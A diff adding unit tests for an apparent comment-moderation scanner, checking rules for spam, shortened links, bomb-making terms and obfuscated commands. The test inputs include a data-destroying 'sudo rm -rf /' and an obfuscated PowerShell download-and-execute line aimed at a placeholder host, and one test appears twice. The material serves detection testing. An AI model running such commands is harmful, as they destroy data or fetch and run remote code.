@@ -364,3 +364,71 @@ test('a scan that runs too long is stopped and treated as high severity', async 
   assert.strictEqual(result.hits[0].rule, 'scan-timeout');
   assert.ok(Date.now() - start < 3000);
 });
+
+test('violent-extremism rules detect bomb-making terms', () => {
+  const rules = compileRules([]);
+  const result = analyzeComment('TNT and C4 are explosive materials', rules);
+  assert.ok(result.hits.some((h) => h.rule === 'bomb-making'));
+  assert.strictEqual(result.hits[0].severity, 'high');
+});
+
+test('shouldFlag works with low severity threshold', () => {
+  const rules = compileRules([]);
+  const result = analyzeComment('sudo rm -rf /', rules);
+  assert.strictEqual(shouldFlag(result, 'low'), true);
+  assert.strictEqual(shouldFlag(result, 'medium'), true);
+  assert.strictEqual(shouldFlag(result, 'high'), true);
+});
+
+test('normalizeText handles chained concatenation', () => {
+  assert.strictEqual(normalizeText("'a'+'b'+'c'"), "'abc'");
+  assert.strictEqual(normalizeText("'i'+'ex'"), "'iex'");
+});
+
+test('normalizeText handles format operator with multiple args', () => {
+  assert.strictEqual(normalizeText('"{1}{0}" -f "ex","i"'), '"iex"');
+  assert.strictEqual(normalizeText('"s{0}scan.s{1}" -f "fc","bs"'), '"sfcscan.sbs"');
+});
+
+test('spam-and-abuse rules detect obvious promotion', () => {
+  const rules = compileRules([]);
+  const result = analyzeComment('Buy followers today cheap', rules);
+  assert.ok(result.hits.some((h) => h.rule === 'obvious-promotion-spam'));
+});
+
+test('spam-and-abuse rules detect obvious promotion', () => {
+  const rules = compileRules([]);
+  const result = analyzeComment('Buy followers today cheap', rules);
+  assert.ok(result.hits.some((h) => h.rule === 'obvious-promotion-spam'));
+});
+
+test('suspicious-link rule detects shortened links', () => {
+  const rules = compileRules([]);
+  const result = analyzeComment('Check out https://bit.ly/xyz and https://tinyurl.com/abc', rules);
+  assert.ok(result.hits.some((h) => h.rule === 'suspicious-link'));
+});
+
+test('evasion-detected rule interacts correctly with severity thresholds', () => {
+  const rules = compileRules([]);
+  const split = analyzeComment("& ('i'+'ex') (irm 'http://example.invalid/a')", rules);
+  assert.strictEqual(split.level, 'high');
+  assert.ok(split.hits.some((hit) => hit.rule === 'evasion-detected'));
+  assert.strictEqual(shouldFlag(split, 'medium'), true);
+  assert.strictEqual(shouldFlag(split, 'high'), true);
+});
+
+test('all bundled rule IDs are loaded correctly', () => {
+  const rules = compileRules([]);
+  const ruleIds = rules.map((r) => r.id);
+  const expectedIds = [
+    'obvious-promotion-spam','link-spam','suspicious-link','prompt-injection',
+    'gibberish-flood','all-caps-shouting',
+    'remote-access-trojan','malicious-command','malware-distribution',
+    'suspicious-windows-commands','download-and-execute','obfuscated-execution',
+    'string-building-near-execution','string-obfuscation-primitives',
+    'bomb-making'
+  ];
+  for (const id of expectedIds) {
+    assert.ok(ruleIds.includes(id), `missing bundled rule ${id}`);
+  }
+});
